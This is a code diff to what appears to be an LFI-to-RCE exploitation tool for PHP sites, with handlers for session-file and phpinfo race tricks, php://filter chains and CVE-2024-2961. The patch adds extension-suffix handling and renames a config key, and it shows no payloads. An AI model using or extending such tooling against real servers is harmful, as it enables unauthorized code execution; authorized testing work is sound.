@@ -212,11 +212,18 @@ class BaseRceHandler:
         """Prepend ``../`` traversal to an absolute path if needed.
 
         Skips traversal for Windows drive-letter paths (e.g. ``C:/...``).
+        When ``suffix_ext`` is set, strip that extension from the path
+        so that include() re-appends it correctly.
         """
         depth = self.config.found_move
+        ext = self.config.suffix_ext
         if depth and not (len(abs_path) >= 2 and abs_path[1] == ':'):
-            return '../' * depth + abs_path.lstrip('/')
-        return abs_path
+            path = '../' * depth + abs_path.lstrip('/')
+        else:
+            path = abs_path
+        if ext and path.endswith(ext):
+            path = path[:-len(ext)]
+        return path
 
     def setup(self):
         """Test if this RCE method works. Returns True on success."""
@@ -593,6 +600,12 @@ class SessionNoCleanupHandler(BaseRceHandler):
         self._session_file = None
 
     def setup(self):
+        if self.config.suffix_ext:
+            self.logger.debug(
+                "session no-cleanup handler: session files have no "
+                f"extension, include() appends '{self.config.suffix_ext}'")
+            return False
+
         self._session_id = 'bttealfi' + random_string()
         self._session_file = self._lfi_path(
             f'{self._save_path}/sess_{self._session_id}')
@@ -716,6 +729,12 @@ class SessionRaceHandler(BaseRceHandler):
         self._fast_network = False
 
     def setup(self):
+        if self.config.suffix_ext:
+            self.logger.debug(
+                "session race handler: session files have no "
+                f"extension, include() appends '{self.config.suffix_ext}'")
+            return False
+
         target = self.config.target.parsed_url
         try:
             start = time.monotonic()
@@ -978,6 +997,11 @@ class PhpinfoRaceHandler(BaseRceHandler):
         from lib.target import ParsedURL
 
         cfg = self.config
+        if cfg.suffix_ext:
+            self.logger.debug(
+                "phpinfo race handler: temp files have no "
+                f"extension, include() appends '{cfg.suffix_ext}'")
+            return False
         if not cfg.phpinfo:
             self.logger.debug("phpinfo race: no --phpinfo URL")
             return False
@@ -1313,7 +1337,7 @@ class PhpFilterHandler(BaseRceHandler):
         self._eval_key = None
         self._cmd_key = None
         self._wrapper_target = self.finding.extra.get(
-            'wrapper_target', self.config.php_wrapper_target)
+            'wrapper_target', self.config.php_wrap_target)
 
     def setup(self):
         self._is_executable = self._test_executable()
@@ -1634,7 +1658,7 @@ class Cve2024_2961Handler(BaseRceHandler):
     def __init__(self, *args, **kwargs):
         super().__init__(*args, **kwargs)
         self._wrapper_target = self.finding.extra.get(
-            'wrapper_target', self.config.php_wrapper_target)
+            'wrapper_target', self.config.php_wrap_target)
         self._shell_path = None
         self._shell_name = None
         self._shell_url = None
